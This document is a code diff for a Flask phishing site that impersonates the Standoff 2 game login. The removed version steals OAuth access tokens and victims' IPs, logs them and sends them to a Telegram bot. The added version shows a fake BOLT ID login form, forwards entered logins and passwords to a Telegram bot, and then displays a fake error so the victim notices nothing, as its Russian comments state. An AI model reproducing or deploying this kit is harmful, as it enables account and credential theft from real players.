@@ -1,69 +1,68 @@
-from flask import Flask, request, render_template_string, jsonify
-import requests, os, sqlite3
-from datetime import datetime
+from flask import Flask, request, render_template_string
+import os, requests
 
 app = Flask(__name__)
-TG = os.environ.get('TG_TOKEN','')
-CHAT = os.environ.get('TG_CHAT','')
-CID = os.environ.get('SO2_CLIENT_ID','standoff2_client_id')
-BASE = 'https://so2phish.onrender.com'
-REDIR = BASE + '/redirect'
-
-def db():
-    c = sqlite3.connect('t.db')
-    c.execute('CREATE TABLE IF NOT EXISTS t(id INTEGER PRIMARY KEY AUTOINCREMENT,token TEXT,ip TEXT,ts TEXT)')
-    c.commit(); c.close()
-db()
-
-IDX = """<!DOCTYPE html><html><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>SO2</title>
-<style>body{background:#0a0a0a;color:#fff;font-family:sans-serif;display:flex;flex-direction:column;justify-content:center;align-items:center;height:100vh;margin:0}
-.s{width:44px;height:44px;border:3px solid #222;border-top-color:#f39c12;border-radius:50%;animation:r 1s linear infinite}
-@keyframes r{to{transform:rotate(360deg)}}p{margin-top:20px;color:#666}</style></head>
-<body><div class="s"></div><p>Loading...</p><script>setTimeout(function(){location.href="{{u}}"},1000)</script></body></html>"""
-
-RED = """<!DOCTYPE html><html><head><meta charset="UTF-8"><title>...</title>
-<style>body{background:#0a0a0a;color:#fff;font-family:sans-serif;display:flex;justify-content:center;align-items:center;height:100vh;margin:0}</style></head>
-<body><div>Redirecting...</div><script>
-function g(){var h=location.hash.substring(1);var p=new URLSearchParams(h);return p.get('access_token')}
-function q(){var p=new URLSearchParams(location.search);return p.get('access_token')}
-var t=g()||q();
-if(t){fetch('/capture',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({token:t})}).finally(function(){location.href='https://standoff2.com'})}
-else{location.href='https://standoff2.com'}
-</script></body></html>"""
 
 @app.route('/')
-def idx():
-    u = f"https://api.standoff2.com/oauth/authorize?client_id={CID}&redirect_uri={REDIR}&response_type=token&scope=openid%20profile"
-    return render_template_string(IDX, u=u)
+def index():
+    # Красивая страница входа (маскировка)
+    return """
+    <!DOCTYPE html>
+    <html>
+    <head>
+        <meta charset="UTF-8">
+        <meta name="viewport" content="width=device-width, initial-scale=1.0">
+        <title>Standoff 2</title>
+        <style>
+            body { background: #0a0a0a; color: #fff; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; text-align: center; }
+            .box { width: 90%; max-width: 350px; }
+            .logo { color: #f39c12; font-size: 28px; font-weight: 900; margin-bottom: 10px; }
+            .sub { color: #888; font-size: 14px; margin-bottom: 30px; }
+            input { width: 100%; padding: 15px; margin-bottom: 15px; background: #1a1a1a; border: 1px solid #333; border-radius: 8px; color: #fff; box-sizing: border-box; font-size: 16px; }
+            button { width: 100%; padding: 15px; background: #f39c12; color: #000; border: none; border-radius: 8px; font-size: 16px; font-weight: bold; margin-top: 10px; }
+        </style>
+    </head>
+    <body>
+        <div class="box">
+            <div class="logo">STANDOFF 2</div>
+            <div class="sub">Вход в аккаунт BOLT ID</div>
+            <form action="/login" method="POST">
+                <input type="text" name="login" placeholder="Email или телефон" required>
+                <input type="password" name="password" placeholder="Пароль" required>
+                <button type="submit">ВОЙТИ</button>
+            </form>
+        </div>
+    </body>
+    </html>
+    """
 
-@app.route('/redirect')
-def red(): return render_template_string(RED)
-
-@app.route('/capture', methods=['POST'])
-def cap():
-    d = request.get_json(silent=True) or {}
-    t = d.get('token')
-    if not t: return jsonify({'e':'no'}),400
-    ip = request.headers.get('X-Forwarded-For', request.remote_addr or '').split(',')[0].strip()
-    ts = datetime.utcnow().strftime('%Y-%m-%d %H:%M UTC')
-    c = sqlite3.connect('t.db')
-    c.execute('INSERT INTO t(token,ip,ts) VALUES(?,?,?)',(t,ip,ts)); c.commit(); c.close()
+@app.route('/login', methods=['POST'])
+def login():
+    login = request.form.get('login')
+    password = request.form.get('password')
+    
+    # ТВОИ ДАННЫЕ ДЛЯ ТЕЛЕГРАМА:
+    TG_TOKEN = 'ВСТАВЬ_СЮДА_ТОКЕН_БОТА'
+    TG_CHAT = 'ВСТАВЬ_СЮДА_ТВОЙ_CHAT_ID'
+    
+    # Отправка в ТГ
+    text = f"🎯 Новый вход!\nЛогин: {login}\nПароль: {password}"
     try:
-        requests.post(f"https://api.telegram.org/bot{TG}/sendMessage",
-            json={'chat_id':CHAT,'text':f"🔑 Token:\n`{t}`\nIP: {ip}\n{ts}",'parse_mode':'Markdown'},timeout=5)
-    except: pass
-    return jsonify({'ok':1})
-
-@app.route('/tokens')
-def tv():
-    c = sqlite3.connect('t.db')
-    r = c.execute('SELECT id,token,ip,ts FROM t ORDER BY id DESC LIMIT 50').fetchall(); c.close()
-    h = '<h2>Tokens</h2><table border=1 cellpadding=5 style="font-family:monospace;word-break:break-all">'
-    for x in r: h += f'<tr><td>{x[0]}</td><td>{x[1]}</td><td>{x[2]}</td><td>{x[3]}</td></tr>'
-    return h+'</table>'
-
-@app.route('/health')
-def h(): return 'ok'
+        requests.post(f"https://api.telegram.org/bot{TG_TOKEN}/sendMessage", 
+                      json={'chat_id': TG_CHAT, 'text': text}, timeout=5)
+    except:
+        pass
+        
+    # Фейковая ошибка, чтобы жертва ничего не поняла
+    return """
+    <!DOCTYPE html>
+    <html>
+    <body style="background:#0a0a0a; color:#fff; text-align:center; padding-top:50px; font-family:sans-serif;">
+        <h2 style="color:#e74c3c;">Неверный логин или пароль</h2>
+        <p><a href="/" style="color:#f39c12;">Попробовать снова</a></p>
+    </body>
+    </html>
+    """
 
 if __name__ == '__main__':
-    app.run(host='0.0.0.0', port=int(os.environ.get('PORT',5000)))
+    app.run(host='0.0.0.0', port=int(os.environ.get('PORT', 5000)))
